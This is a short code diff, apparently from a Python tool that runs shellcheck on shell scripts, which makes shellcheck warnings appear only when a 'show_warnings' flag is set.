-            message = f"Shellcheck found potential issues:\n{md_codeblock('', output)}"
-            return True, False, message
+            if show_warnings:
+                message = (
+                    f"Shellcheck found potential issues:\n{md_codeblock('', output)}"
+                )
+                return True, False, message
 
         return False, False, ""
     except (OSError, subprocess.SubprocessError):
